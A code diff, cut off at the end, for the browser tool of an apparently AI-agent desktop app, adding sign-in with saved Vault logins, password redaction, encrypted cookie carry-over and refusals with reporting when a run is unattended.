@@ -22,13 +22,18 @@ use std::time::{Duration, Instant};
 use chromiumoxide::browser::{Browser, BrowserConfig};
 use chromiumoxide::cdp::browser_protocol::network::{Cookie, CookieParam, TimeSinceEpoch};
 use chromiumoxide::cdp::browser_protocol::page::CaptureScreenshotFormat;
-use chromiumoxide::cdp::browser_protocol::storage::{GetCookiesParams, SetCookiesParams};
+use chromiumoxide::cdp::browser_protocol::storage::{ClearCookiesParams, GetCookiesParams, SetCookiesParams};
 use chromiumoxide::page::{Page, ScreenshotParams};
 use futures_util::StreamExt;
 use tokio::sync::Mutex as AsyncMutex;
 
 use crate::permissions::{Decision, PageRef, PermissionRequest};
 
+use crate::runtime::proxy::until_cancelled;
+
+mod signin;
+
+use super::browser_step::{self, Action, Step, Target};
 use super::decide::pagecheck::{self, CardAnswer, PageRead, Wall};
 use super::toolsets::{mark_untrusted, set_step_note, ToolContext};
 
@@ -107,6 +112,18 @@ pub fn tool_specs() -> serde_json::Value {
         {
             "type": "function",
             "function": {
+                "name": "browser_sign_in",
+                "description": "Sign in on the open page with a login saved in the Vault. Give the login's name. You never see or type the password.",
+                "parameters": {
+                    "type": "object",
+                    "properties": { "login": { "type": "string", "description": "The name of the saved login." } },
+                    "required": ["login"]
+                }
+            }
+        },
+        {
+            "type": "function",
+            "function": {
                 "name": "browser_scroll",
                 "description": "Scroll the open page.",
                 "parameters": {
@@ -144,7 +161,7 @@ pub fn tool_specs() -> serde_json::Value {
 pub fn handles(name: &str) -> bool {
     matches!(
         name,
-        "browse" | "browser_click" | "browser_type" | "browser_press" | "browser_scroll"
+        "browse" | "browser_click" | "browser_type" | "browser_press" | "browser_sign_in" | "browser_scroll"
             | "browser_read" | "browser_screenshot"
     )
 }
@@ -171,6 +188,10 @@ pub fn describe(name: &str, args: &serde_json::Value) -> (String, String) {
             let key = args.get("key").and_then(|v| v.as_str()).unwrap_or("a key");
             ("pressed".into(), key.to_string())
         }
+        "browser_sign_in" => {
+            let login = args.get("login").and_then(|v| v.as_str()).unwrap_or("a login");
+            ("signed in with".into(), format!("\u{201c}{login}\u{201d}"))
+        }
         "browser_scroll" => ("scrolled".into(), String::new()),
         "browser_read" => ("read".into(), "the open page".into()),
         "browser_screenshot" => ("photographed".into(), "the open page".into()),
@@ -183,13 +204,8 @@ pub async fn execute(
     name: &str,
     args: &serde_json::Value,
 ) -> Result<String, String> {
-    if ctx.headless {
-        return Err(
-            "Browsing needs someone to approve the first visit to a site — an unattended \
-             run can't ask, so it stopped instead of guessing."
-                .to_string(),
-        );
-    }
+    // `VLT-15`: an unattended run browses too, but it never asks. What needs a yes is refused where
+    // it would have been asked (`gate_domain`, `guard_step`, `hand_over`, `browser_sign_in`).
     let pool: &BrowserPool = ctx
         .browser_pool
         .ok_or_else(|| "the browser isn't available right now".to_string())?;
@@ -198,11 +214,64 @@ pub async fn execute(
         "browser_click" => click(ctx, pool, args).await,
         "browser_type" => type_into(ctx, pool, args).await,
         "browser_press" => press(ctx, pool, args).await,
+        "browser_sign_in" => signin::sign_in(ctx, pool, args).await,
         "browser_scroll" => scroll(ctx, pool, args).await,
         "browser_read" => read(ctx, pool).await,
         "browser_screenshot" => screenshot(ctx, pool, args).await,
         other => Err(format!("Browser doesn't handle '{other}'.")),
     }
+}
+
+// ---- what an unattended run was refused (VLT-15) ----
+
+/// What each unattended run was refused, by conversation, so that the task's answer can say so and
+/// the morning shows it. Only a headless run adds to it.
+static REFUSED: std::sync::OnceLock<std::sync::Mutex<HashMap<String, Vec<String>>>> = std::sync::OnceLock::new();
+
+/// Most lines kept for one run.
+const REFUSED_CAP: usize = 12;
+
+/// Hand back the line a refusal says, noting it first when nobody is here to ask.
+fn refuse(ctx: &ToolContext<'_>, line: String) -> String {
+    if ctx.headless {
+        note_refused(ctx.conversation_id, &line);
+    }
+    line
+}
+
+fn note_refused(conversation_id: &str, line: &str) {
+    let mut all = REFUSED.get_or_init(Default::default).lock().unwrap_or_else(|e| e.into_inner());
+    let list = all.entry(conversation_id.to_string()).or_default();
+    if list.len() < REFUSED_CAP && !list.iter().any(|l| l == line) {
+        list.push(line.to_string());
+    }
+}
+
+/// The task's answer with what the run was refused added under it, or as it was when nothing was.
+pub fn with_refusals(answer: &str, refused: &[String]) -> String {
+    if refused.is_empty() {
+        return answer.to_string();
+    }
+    let lines: Vec<String> = refused.iter().map(|l| format!("- {l}")).collect();
+    format!("{}\n\nNot done, because nobody was here to ask:\n{}", answer.trim_end(), lines.join("\n"))
+}
+
+/// What a helper agent of an unattended run was refused goes to the run that started it, so the
+/// task's answer says it too. The scheduler only reads its own chat's list.
+pub fn pass_refusals(from: &str, to: &str) {
+    for line in take_refusals(from) {
+        note_refused(to, &line);
+    }
+}
+
+/// What the run was refused, once: the scheduler adds it to the task's answer (`VLT-15`).
+pub fn take_refusals(conversation_id: &str) -> Vec<String> {
+    REFUSED
+        .get_or_init(Default::default)
+        .lock()
+        .unwrap_or_else(|e| e.into_inner())
+        .remove(conversation_id)
+        .unwrap_or_default()
 }
 
 // ---- domain refusal ----
@@ -280,6 +349,11 @@ struct BrowserSession {
     /// because the person looked at the card and answered it. Asking again would
     /// be nagging.
     unchecked: HashSet<String>,
+    /// Logins (by Vault id) the person let this chat sign in with (`VLT-10`).
+    vault_ok: HashSet<String>,
+    /// The website of a login the person typed in a window they were handed, offered to the Vault
+    /// (`VLT-11`). Cleared by saving it or turning it down.
+    login_offer: Option<String>,
     pub title: String,
     pub domain: String,
     pub screenshot: Option<PathBuf>,
@@ -297,7 +371,8 @@ struct BrowserSession {
 
 impl BrowserSession {
     fn note(&mut self, line: String) {
-        self.trail.push(line);
+        // `VLT-9`: the trail is shown, saved and read back, so no Vault value gets in.
+        self.trail.push(crate::vault::redact::clean(&line));
         if self.trail.len() > TRAIL_CAP {
             self.trail.remove(0);
         }
@@ -310,6 +385,7 @@ impl BrowserSession {
             screenshot: self.screenshot.as_ref().map(|p| p.to_string_lossy().to_string()),
             trail: self.trail.clone(),
             closed: false,
+            login_offer: self.login_offer.clone(),
         }
     }
 }
@@ -339,6 +415,8 @@ fn publish(ctx: &ToolContext<'_>, session: &BrowserSession) {
 #[derive(Default)]
 pub struct BrowserPool {
     sessions: AsyncMutex<HashMap<String, BrowserSession>>,
+    typed: std::sync::Mutex<HashMap<String, TypedLogin>>,
+    typed_count: std::sync::atomic::AtomicU64,
 }
 
 /// A snapshot for the Workbench Browser panel (`BRW-UI-1`).
@@ -351,6 +429,26 @@ pub struct BrowserPanelState {
     /// The session has ended — the panel says "I closed the page." and keeps
     /// the trail, rather than vanishing as if nothing had happened.
     pub closed: bool,
+    /// A login the person typed in the window they were handed, offered to the Vault: the website
+    /// it was for (`VLT-11`).
+    pub login_offer: Option<String>,
+}
+
+/// What the person typed into a sign-in form, held in memory for a few minutes (`VLT-11`). Never in
+/// the trail, a log, the activity list or anything the model reads.
+struct TypedLogin {
+    origin: String,
+    username: String,
+    password: String,
+    at: Instant,
+}
+
+/// How long a typed login can still be saved.
+const TYPED_KEPT: Duration = Duration::from_secs(10 * 60);
+
+/// The redactor's entry for what is being typed in a chat's window right now.
+fn live_typed_id(conversation_id: &str) -> String {
+    format!("typed-live-{conversation_id}")
 }
 
 impl BrowserPool {
@@ -366,13 +464,21 @@ impl BrowserPool {
     /// `BRW-UI-1`'s "Stop browsing" — drops the session, which closes the
     /// devtools connection; `Browser`'s `Drop` kills the child process
     /// (`kill_on_drop`), so no explicit `.close()` await is required here.
-    pub async fn stop(&self, conversation_id: &str) -> bool {
-        self.sessions.lock().await.remove(conversation_id).is_some()
+    pub async fn stop(&self, conversation_id: &str, db: &crate::db::Db) -> bool {
+        let session = self.sessions.lock().await.remove(conversation_id);
+        match session {
+            Some(s) => {
+                // `VLT-13`: what the chat signed in to is kept for the next one.
+                save_jar(crate::vault::system(), db, &s).await;
+                true
+            }
+            None => false,
+        }
     }
 
     /// Close every session idle past `IDLE_TIMEOUT`, returning whose. Called
     /// on a minute tick from `spawn_idle_sweep`.
-    async fn sweep(&self) -> Vec<String> {
+    async fn sweep(&self, db: Option<&crate::db::Db>) -> Vec<String> {
         let mut sessions = self.sessions.lock().await;
         let stale: Vec<String> = sessions
             .iter()
@@ -380,7 +486,11 @@ impl BrowserPool {
             .map(|(id, _)| id.clone())
             .collect();
         for id in &stale {
-            sessions.remove(id);
+            if let Some(session) = sessions.remove(id) {
+                if let (Some(db), false) = (db, is_preview_key(id)) {
+                    save_jar(crate::vault::system(), db, &session).await;
+                }
+            }
         }
         stale
     }
@@ -417,7 +527,8 @@ impl BrowserPool {
         }
     }
 
-    async fn ensure(&self, conversation_id: &str, profile_root: &Path) -> Result<(), String> {
+    /// `db` is where carried sign-ins are read from (`VLT-13`); a preview of our own page has none.
+    async fn ensure(&self, conversation_id: &str, profile_root: &Path, db: Option<&crate::db::Db>) -> Result<(), String> {
         {
             let sessions = self.sessions.lock().await;
             if sessions.contains_key(conversation_id) {
@@ -425,8 +536,105 @@ impl BrowserPool {
             }
         }
         let session = launch(conversation_id, profile_root, false).await?;
+        if let Some(db) = db {
+            refill_saved(crate::vault::system(), db, &session._browser).await;
+        }
         self.sessions.lock().await.insert(conversation_id.to_string(), session);
         Ok(())
+    }
+
+    /// Keep the newest login the person typed in this chat, and teach the redactor its password at
+    /// once. The field is read every second while the person types, so the redactor holds one entry
+    /// per chat that each new reading replaces: a half-typed password (`correc` of `correcthorse`)
+    /// must not stay behind and hide ordinary words. `commit_typed` keeps the last one for good.
+    fn keep_typed(&self, conversation_id: &str, t: signin::Typed) {
+        let mut typed = self.typed.lock().unwrap();
+        let same = typed
+            .get(conversation_id)
+            .is_some_and(|old| old.password == t.password && old.origin == t.origin && old.username == t.username);
+        if same {
+            return;
+        }
+        crate::vault::redact::know(&live_typed_id(conversation_id), "a password you typed", &t.password);
+        typed.insert(
+            conversation_id.to_string(),
+            TypedLogin { origin: t.origin, username: t.username, password: t.password, at: Instant::now() },
+        );
+    }
+
+    /// The window was closed: the last password typed in it since `since` is known to the redactor
+    /// for as long as the app runs, saved or not (`VLT-9`).
+    fn commit_typed(&self, conversation_id: &str, since: Instant) {
+        let typed = self.typed.lock().unwrap();
+        crate::vault::redact::forget(&live_typed_id(conversation_id));
+        if let Some(t) = typed.get(conversation_id).filter(|t| t.at >= since) {
+            let n = self.typed_count.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
+            crate::vault::redact::know(&format!("typed-{n}"), "a password you typed", &t.password);
+        }
+    }
+
+    /// "Forget sign-ins" (`VLT-13`): the carried cookies are deleted, every open browser drops its
+    /// cookies, and the Chrome profiles of the chats not browsing now are deleted, so that no chat is
+    /// still signed in anywhere. The lock is held throughout, so no session saves its jar in between.
+    pub async fn forget_signins(&self, db: &crate::db::Db, data_dir: &Path) -> Result<(), String> {
+        let sessions = self.sessions.lock().await;
+        for session in sessions.values() {
+            let _ = session._browser.execute(ClearCookiesParams::default()).await;
+        }
+        if let Ok(entries) = std::fs::read_dir(data_dir.join("browser-profiles")) {
+            for entry in entries.flatten() {
+                if !sessions.contains_key(entry.file_name().to_string_lossy().as_ref()) {
+                    let _ = std::fs::remove_dir_all(entry.path());
+                }
+            }
+        }
+        db.delete_browser_cookies().map_err(|e| e.to_string())
+    }
+
+    /// The login typed in this chat, if it is still fresh. Takes it out.
+    fn take_typed(&self, conversation_id: &str) -> Option<TypedLogin> {
+        self.typed.lock().unwrap().remove(conversation_id).filter(|t| t.at.elapsed() < TYPED_KEPT)
+    }
+
+    /// Whether a typed login is waiting and its website may be saved: https, or this computer.
+    fn typed_offer(&self, conversation_id: &str) -> Option<String> {
+        let typed = self.typed.lock().unwrap();
+        let t = typed.get(conversation_id).filter(|t| t.at.elapsed() < TYPED_KEPT)?;
+        let origin = crate::vault::origin::normalise(&t.origin).ok()?;
+        Some(crate::vault::origin::host_of(&origin))
+    }
+
+    /// `VLT-11`'s Save: the typed login goes into the Vault.
+    pub async fn save_offered_login(&self, conversation_id: &str, db: &crate::db::Db) -> Result<crate::vault::Login, String> {
+        let typed = self.take_typed(conversation_id).ok_or("That login is no longer there to save. Sign in again and I will offer it.")?;
+        let vault = crate::vault::system();
+        let (login, _new) = vault.save_typed(db, &typed.origin, &typed.username, &typed.password)?;
+        vault.log_use(db, &login.id, "save", "done", Some(conversation_id), Some(&login.host));
+        self.clear_offer(conversation_id).await;
+        Ok(login)
+    }
+
+    /// `VLT-11`'s Not now: the typed login is dropped.
+    pub async fn dismiss_login_offer(&self, conversation_id: &str) {
+        self.typed.lock().unwrap().remove(conversation_id);
+        self.clear_offer(conversation_id).await;
+    }
+
+    async fn clear_offer(&self, conversation_id: &str) {
+        if let Some(s) = self.sessions.lock().await.get_mut(conversation_id) {
+            s.login_offer = None;
+        }
+    }
+
+    /// Whether the person let this chat sign in with the Vault login `id`.
+    async fn vault_ok(&self, conversation_id: &str, id: &str) -> bool {
+        self.sessions.lock().await.get(conversation_id).is_some_and(|s| s.vault_ok.contains(id))
+    }
+
+    async fn allow_login(&self, conversation_id: &str, id: &str) {
+        if let Some(s) = self.sessions.lock().await.get_mut(conversation_id) {
+            s.vault_ok.insert(id.to_string());
+        }
     }
 
     /// The person answered the page card without taking over: stop checking this
@@ -449,7 +657,8 @@ pub fn spawn_idle_sweep(app: tauri::AppHandle) {
             // A session closed behind the user's back still has to say so —
             // otherwise the Browser panel keeps claiming to be looking at a
             // page whose Chrome process is long gone.
-            for conversation_id in pool.sweep().await {
+            let db = app.try_state::<crate::db::Db>();
+            for conversation_id in pool.sweep(db.as_deref()).await {
                 // A preview session was never on screen (`ART-6`), so its
                 // closing is not news the Browser panel can use.
                 if is_preview_key(&conversation_id) {
@@ -542,6 +751,8 @@ async fn launch(conversation_id: &str, profile_root: &Path, headed: bool) -> Res
         last_used: Instant::now(),
         approved: HashSet::new(),
         unchecked: HashSet::new(),
+        vault_ok: HashSet::new(),
+        login_offer: None,
         title: String::new(),
         domain: String::new(),
         screenshot: None,
@@ -567,6 +778,13 @@ async fn gate_domain(ctx: &ToolContext<'_>, pool: &BrowserPool, host: &str) -> R
     if ctx.db.has_capability_grant("domain", host).unwrap_or(false) {
         pool.approve(ctx.conversation_id, host).await;
         return Ok(());
+    }
+    // `VLT-15`: nobody is here to ask, so only a site that was allowed with Always is opened.
+    if ctx.headless {
+        return Err(refuse(
+            ctx,
+            format!("{host} needs your yes the first time, and nobody is here. It was not opened. Allow it with Always in Settings, or visit it once yourself."),
+        ));
     }
     let id = format!("perm_{}", uuid::Uuid::new_v4());
     let rx = ctx.perms.open_request(&id);
@@ -636,7 +854,26 @@ async fn finish_action(
     check: bool,
 ) -> Result<String, String> {
     let looking = check && crate::experiments::is_on(ctx.db, "fast-slow");
-    let landed = land(ctx, pool, note, shoot, looking).await?;
+    let landed = land(ctx, pool, note, shoot, looking, check).await?;
+    // `VLT-5`: a password field stops the browser, found by code, on any model and
+    // with the fast-slow experiment off. It wins over the quick look below.
+    if let Some(stop) = &landed.login {
+        // A saved login fits this page: the model can sign in, so nobody is handed anything.
+        let mut fitting = crate::vault::system().matching(ctx.db, &stop.url).unwrap_or_default();
+        // `VLT-15`: nobody is here to say yes, so only a login with an Always grant can be used.
+        if ctx.headless {
+            fitting.retain(|l| ctx.db.has_capability_grant("vault-login", &l.id).unwrap_or(false));
+        }
+        if !fitting.is_empty() && matches!(crate::vault::system().health(ctx.db), crate::vault::Health::Open) {
+            let names: Vec<String> = fitting.iter().take(3).map(|l| format!("\u{201c}{}\u{201d}", l.name)).collect();
+            return Ok(format!(
+                "{}\n\nThis page asks for a password. A saved login fits: use browser_sign_in with {}.",
+                landed.body,
+                names.join(" or ")
+            ));
+        }
+        return hand_over(ctx, pool, &stop.url, stop.shot.as_deref(), &landed.host, Wall::Login, 1.0, "", landed.body).await;
+    }
     let Some(seen) = landed.seen else { return Ok(landed.body) };
     // Neither the model nor the person is waited on while the session is locked.
     let state = {
@@ -648,7 +885,9 @@ async fn finish_action(
     match look.read {
         PageRead::Fine => Ok(landed.body),
         PageRead::Error(p) => Ok(format!("{}\n\n{}", landed.body, pagecheck::error_note(p))),
-        PageRead::Stop { wall, p } => hand_over(ctx, pool, &seen, &landed.host, wall, p, &look.decision, landed.body).await,
+        PageRead::Stop { wall, p } => {
+            hand_over(ctx, pool, &seen.url, Some(seen.shot.as_path()), &landed.host, wall, p, &look.decision, landed.body).await
+        }
     }
 }
 
@@ -662,6 +901,16 @@ struct Landed {
     body: String,
     /// Set when a quick look is to be taken at this page.
     seen: Option<Seen>,
+    /// Set when a password field is on the page and the person has not waved this
+    /// host on (`VLT-5`).
+    login: Option<LoginStop>,
+}
+
+/// The page a password field stopped the browser at. The picture is the panel's,
+/// and may be missing when the page would not photograph.
+struct LoginStop {
+    url: String,
+    shot: Option<PathBuf>,
 }
 
 /// The page a quick look is taken at.
@@ -673,36 +922,49 @@ struct Seen {
 
 /// Refresh the panel, note what happened and read the page. `looking` also takes
 /// the screenshot a quick look needs, unless the person already waved this host on.
+/// `login_check` looks for a password field (`VLT-5`), with the same exception.
 async fn land(
     ctx: &ToolContext<'_>,
     pool: &BrowserPool,
     note: String,
     shoot: bool,
     looking: bool,
+    login_check: bool,
 ) -> Result<Landed, String> {
-    let (host, text, seen) = {
+    let (host, text, seen, login) = {
         let mut sessions = pool.sessions.lock().await;
         let session = sessions
             .get_mut(ctx.conversation_id)
             .ok_or("the browser session closed while I was working")?;
         settle(session).await;
         session.note(note);
-        let looking = looking && !session.unchecked.contains(&session.domain);
-        if shoot || looking {
+        let waved = session.unchecked.contains(&session.domain);
+        let looking = looking && !waved;
+        let text = visible_text(&session.page).await?;
+        let password = login_check && !waved && password_field_shown(&session.page).await;
+        if shoot || looking || password {
             capture_auto(session, ctx.data_dir).await;
         }
         publish(ctx, session);
         let host = session.domain.clone();
-        let text = visible_text(&session.page).await?;
         let url = session.page.url().await.ok().flatten().unwrap_or_default();
-        let seen = match (&session.screenshot, looking) {
+        let login = password.then(|| LoginStop { url: url.clone(), shot: session.screenshot.clone() });
+        let seen = match (&session.screenshot, looking && !password) {
             (Some(shot), true) => Some(Seen { url, title: session.title.clone(), shot: shot.clone() }),
             _ => None,
         };
-        (host, text, seen)
+        (host, text, seen, login)
     };
     let body = mark_untrusted(ctx, &format!("page at {host}"), &clamp(&text, BROWSE_CAP));
-    Ok(Landed { host, text, body, seen })
+    Ok(Landed { host, text, body, seen, login })
+}
+
+/// A password field the person could see is on the page.
+async fn password_field_shown(page: &Page) -> bool {
+    match page.evaluate(PASSWORD_JS).await {
+        Ok(v) => v.into_value::<bool>().unwrap_or(false),
+        Err(_) => false,
+    }
 }
 
 /// `USE-UI-9`: the check could not call the page ordinary, so the browser is
@@ -712,7 +974,8 @@ async fn land(
 async fn hand_over(
     ctx: &ToolContext<'_>,
     pool: &BrowserPool,
-    seen: &Seen,
+    url: &str,
+    shot: Option<&Path>,
     host: &str,
     wall: Wall,
     p: f32,
@@ -727,6 +990,26 @@ async fn hand_over(
             Wall::Unsure => "stopped at a page I could not place",
         },
     );
+    // `VLT-15`: there is no one to hand the browser to. The page is left as it is.
+    if ctx.headless {
+        let (stopped, told) = match wall {
+            Wall::Login => (
+                format!("Stopped at a login page on {host}: nobody is here to sign in."),
+                "This page asks for a password and nobody is here to sign in. Stop here: do not try other pages of this site, and say in your answer that you could not sign in.",
+            ),
+            Wall::Captcha => (
+                format!("Stopped at a check on {host}: nobody is here to pass it."),
+                "This page asks for a check only a person can pass, and nobody is here. Stop here and say in your answer that you could not get past it.",
+            ),
+            Wall::Unsure => (
+                format!("Stopped at a page on {host} that I could not place: nobody is here to look at it."),
+                "This page could not be told from a login, a check or a payment, and nobody is here to look at it. Stop here and say in your answer that you stopped.",
+            ),
+        };
+        note_trail(ctx, pool, stopped.clone()).await;
+        refuse(ctx, stopped);
+        return Ok(told.to_string());
+    }
     let id = format!("perm_{}", uuid::Uuid::new_v4());
     let rx = ctx.perms.open_request(&id);
     ctx.sink.send_permission(PermissionRequest::page_stop(
@@ -735,8 +1018,13 @@ async fn hand_over(
         PageRef {
             host: host.to_string(),
             wall: wall.code().to_string(),
-            screenshot: Some(seen.shot.to_string_lossy().to_string()),
-            note: pagecheck::card_line(wall, p),
+            screenshot: shot.map(|s| s.to_string_lossy().to_string()),
+            // A stop raised by code has no decision behind it, so no quick decision to credit.
+            note: if decision.is_empty() {
+                "login page \u{b7} a password field is on the page".to_string()
+            } else {
+                pagecheck::card_line(wall, p)
+            },
         },
     ));
     let answer = match rx.await.unwrap_or(Decision::Deny) {
@@ -746,7 +1034,7 @@ async fn hand_over(
     };
     pagecheck::label_card(ctx.db, decision, answer);
     match answer {
-        CardAnswer::Open => take_over(ctx, pool, &seen.url, host, wall).await,
+        CardAnswer::Open => take_over(ctx, pool, url, host, wall).await,
         CardAnswer::Fine => {
             pool.waive_check(ctx.conversation_id, host).await;
             Ok(body)
@@ -763,6 +1051,7 @@ async fn hand_over(
 struct Carry {
     approved: HashSet<String>,
     unchecked: HashSet<String>,
+    vault_ok: HashSet<String>,
     trail: Vec<String>,
 }
 
@@ -780,6 +1069,58 @@ async fn close_session(session: BrowserSession) {
 /// included.
 async fn cookie_jar(browser: &Browser) -> Option<Vec<Cookie>> {
     browser.execute(GetCookiesParams::default()).await.ok().map(|r| r.result.cookies)
+}
+
+/// What the sealed cookies of one site are bound to.
+fn cookie_aad(site: &str) -> String {
+    format!("poiesis-vault|v1|cookies|{site}")
+}
+
+/// The cookies worth carrying to another chat, by the site they belong to (`VLT-13`): only those of a
+/// host this session was allowed to open, and not the ones that have run out.
+fn carried(cookies: Vec<Cookie>, approved: &HashSet<String>, now_secs: f64) -> HashMap<String, Vec<Cookie>> {
+    let mut out: HashMap<String, Vec<Cookie>> = HashMap::new();
+    for c in cookies {
+        let site = c.domain.trim_start_matches('.').to_ascii_lowercase();
+        if site.is_empty() || (!c.session && c.expires > 0.0 && c.expires < now_secs) {
+            continue;
+        }
+        if approved.iter().any(|h| *h == site || h.ends_with(&format!(".{site}"))) {
+            out.entry(site).or_default().push(c);
+        }
+    }
+    out
+}
+
+fn now_secs() -> f64 {
+    std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH).map(|d| d.as_secs_f64()).unwrap_or(0.0)
+}
+
+/// Keep this session's sign-ins, sealed, for the next chat to start with (`VLT-13`). Does nothing
+/// when the Vault cannot be opened.
+async fn save_jar(vault: &crate::vault::Vault, db: &crate::db::Db, session: &BrowserSession) {
+    let Some(cookies) = cookie_jar(&session._browser).await else { return };
+    for (site, list) in carried(cookies, &session.approved, now_secs()) {
+        let Ok(json) = serde_json::to_vec(&list) else { continue };
+        if let Some(sealed) = vault.seal_for(db, &cookie_aad(&site), &json) {
+            let _ = db.put_browser_cookies(&site, &sealed);
+        }
+    }
+}
+
+/// Put every kept sign-in into a browser that has just started, before its first page. Which sites a
+/// chat may open is still the domain gate's to say.
+async fn refill_saved(vault: &crate::vault::Vault, db: &crate::db::Db, browser: &Browser) {
+    let Ok(rows) = db.list_browser_cookies() else { return };
+    let now = now_secs();
+    let mut all: Vec<Cookie> = Vec::new();
+    for (site, sealed) in rows {
+        let Some(plain) = vault.open_for(db, &cookie_aad(&site), &sealed) else { continue };
+        if let Ok(list) = serde_json::from_slice::<Vec<Cookie>>(&plain) {
+            all.extend(list.into_iter().filter(|c| c.session || c.expires <= 0.0 || c.expires >= now));
+        }
+    }
+    refill_jar(browser, all).await;
 }
 
 fn as_param(c: Cookie) -> CookieParam {
@@ -848,12 +1189,19 @@ async fn take_over(
         .ok_or("the browser session closed while I was working")?;
     old.note("handed the browser to you".to_string());
     publish(ctx, &old);
-    let carry = Carry { approved: old.approved.clone(), unchecked: old.unchecked.clone(), trail: old.trail.clone() };
+    let carry = Carry {
+        approved: old.approved.clone(),
+        unchecked: old.unchecked.clone(),
+        vault_ok: old.vault_ok.clone(),
+        trail: old.trail.clone(),
+    };
+    save_jar(crate::vault::system(), ctx.db, &old).await;
     close_session(old).await;
 
     let reopen = |carry: Carry, mut session: BrowserSession| {
         session.approved = carry.approved;
         session.unchecked = carry.unchecked;
+        session.vault_ok = carry.vault_ok;
         session.trail = carry.trail;
         session
     };
@@ -898,12 +1246,17 @@ async fn take_over(
         if let Ok(Some(now)) = window.page.url().await {
             ended = Some(now);
         }
+        // `VLT-11`: a login the person types here may be offered to the Vault afterwards.
+        if let Some(typed) = signin::read_typed(&window.page).await {
+            pool.keep_typed(ctx.conversation_id, typed);
+        }
         if let Some(jar) = cookie_jar(&window._browser).await {
             cookies = jar;
         }
         tokio::time::sleep(Duration::from_secs(1)).await;
     }
     close_session(window).await;
+    pool.commit_typed(ctx.conversation_id, started);
     if stopped {
         return Err("You stopped the run while the browser window was open.".to_string());
     }
@@ -917,11 +1270,14 @@ async fn take_over(
     }
     carry.unchecked.insert(host.to_string());
     fresh = reopen(carry, fresh);
+    fresh.login_offer = pool.typed_offer(ctx.conversation_id);
     refill_jar(&fresh._browser, cookies).await;
+    // What the person just signed in to is kept for other chats too.
+    save_jar(crate::vault::system(), ctx.db, &fresh).await;
     fresh.page.goto(&back).await.map_err(|e| e.to_string())?;
     let _ = fresh.page.wait_for_navigation().await;
     pool.sessions.lock().await.insert(ctx.conversation_id.to_string(), fresh);
-    let page = land(ctx, pool, "took the browser back from you".to_string(), true, false).await?;
+    let page = land(ctx, pool, "took the browser back from you".to_string(), true, false, false).await?;
     let why = match wall {
         Wall::Login => "to sign in",
         Wall::Captcha => "to pass a check",
@@ -944,7 +1300,7 @@ async fn browse(ctx: &ToolContext<'_>, pool: &BrowserPool, args: &serde_json::Va
     }
     let host = host_of(url).ok_or("that doesn't look like a web address")?;
 
-    pool.ensure(ctx.conversation_id, ctx.data_dir).await?;
+    pool.ensure(ctx.conversation_id, ctx.data_dir, Some(ctx.db)).await?;
     gate_domain(ctx, pool, &host).await?;
 
     {
@@ -973,33 +1329,40 @@ async fn browse(ctx: &ToolContext<'_>, pool: &BrowserPool, args: &serde_json::Va
 async fn click(ctx: &ToolContext<'_>, pool: &BrowserPool, args: &serde_json::Value) -> Result<String, String> {
     let text = args.get("text").and_then(|v| v.as_str()).map(str::trim).filter(|v| !v.is_empty());
     let selector = args.get("selector").and_then(|v| v.as_str()).map(str::trim).filter(|v| !v.is_empty());
-    if text.is_none() && selector.is_none() {
-        return Err("give me either 'text' (what the link/button says) or a 'selector'".to_string());
-    }
+    let (mode, arg) = match (selector, text) {
+        (Some(sel), _) => ("selector", sel),
+        (None, Some(t)) => ("text", t),
+        (None, None) => {
+            return Err("give me either 'text' (what the link/button says) or a 'selector'".to_string());
+        }
+    };
 
-    let (before_url, clicked_label) = {
+    // Find the element and say what it is before touching it (`VLT-1`).
+    let (before_url, target) = {
         let mut sessions = pool.sessions.lock().await;
         let session = sessions.get_mut(ctx.conversation_id).ok_or("open a page first with browse")?;
         session.last_used = Instant::now();
         let before_url = session.page.url().await.ok().flatten().unwrap_or_default();
+        match describe_target(&session.page, mode, arg).await? {
+            Found::Target(t) => (before_url, t),
+            Found::Missing(candidates) => return Err(missing_text(mode, arg, &candidates)),
+        }
+    };
 
-        // What was really clicked, which is rarely character-for-character
-        // what the model asked for — the trail should say the former.
-        let label = if let Some(sel) = selector {
-            let el = session
-                .page
-                .find_element(sel)
-                .await
-                .map_err(|e| format!("couldn't find {sel}: {e}"))?;
-            el.click().await.map_err(|e| e.to_string())?;
-            sel.to_string()
-        } else if let Some(t) = text {
-            click_by_text(&session.page, t).await?
-        } else {
-            String::new()
-        };
+    // Sending, committing and paying wait for a yes (`VLT-3`). The element that
+    // was judged is the one that is clicked.
+    let host = host_of(&before_url).unwrap_or_default();
+    guard_step(ctx, pool, &target, &Action::Click, &host, ("marked", "")).await?;
+
+    // What was really clicked, which is rarely character-for-character what the
+    // model asked for: the trail should say the former.
+    let clicked_label = {
+        let mut sessions = pool.sessions.lock().await;
+        let session = sessions.get_mut(ctx.conversation_id).ok_or("the browser session closed while I was working")?;
+        session.last_used = Instant::now();
+        click_marked(&session.page).await?;
         let _ = session.page.wait_for_navigation().await;
-        (before_url, label)
+        if target.name.is_empty() { arg.to_string() } else { target.name.clone() }
     };
 
     // The click may have navigated to a new domain (a redirect, or an
@@ -1012,9 +1375,16 @@ async fn click(ctx: &ToolContext<'_>, pool: &BrowserPool, args: &serde_json::Val
     finish_action(ctx, pool, format!("clicked \u{201c}{clicked_label}\u{201d}"), moved, true).await
 }
 
-/// Find and click a link or button by what it says.
+/// Find the element a click or a key press would land on, and describe it without
+/// touching it (`VLT-1`). The element is marked `data-poiesis-target="1"` (and the
+/// mark taken off any other), so that what is clicked after a yes is the element
+/// that was judged, not whatever the same words match a moment later.
 ///
-/// Matching is deliberately forgiving, because the text the model passes here
+/// `mode` says where the element comes from: `text` (what it says), `selector`,
+/// `active` (the focused element, for a key press) or `marked` (the one already
+/// marked, for the check after a yes). `arg` is the text, the selector or the key.
+///
+/// Matching by text is deliberately forgiving, because the text the model passes
 /// came from `innerText` a few steps earlier and will not survive a round trip
 /// intact. Three things went wrong with strict XPath matching, all of them in
 /// one real transcript trying to click an ORF headline:
@@ -1029,63 +1399,144 @@ async fn click(ctx: &ToolContext<'_>, pool: &BrowserPool, args: &serde_json::Val
 ///   invites the same guess again with different quotes, which is exactly what
 ///   happened, twice. Naming what *is* clickable turns a dead end into a
 ///   retry that can work.
-///
-/// Returns the text actually clicked, which is what the trail should say —
-/// not the model's approximation of it.
-const CLICK_BY_TEXT_JS: &str = r#"
+const TARGET_JS: &str = r#"
 (() => {
-  const needle = __NEEDLE__;
+  const mode = __MODE__;
+  const arg = __ARG__;
+  const MARK = "data-poiesis-target";
   // Fold away everything that differs between what a page renders and what
   // comes back through a model: smart quotes, dashes, runs of whitespace.
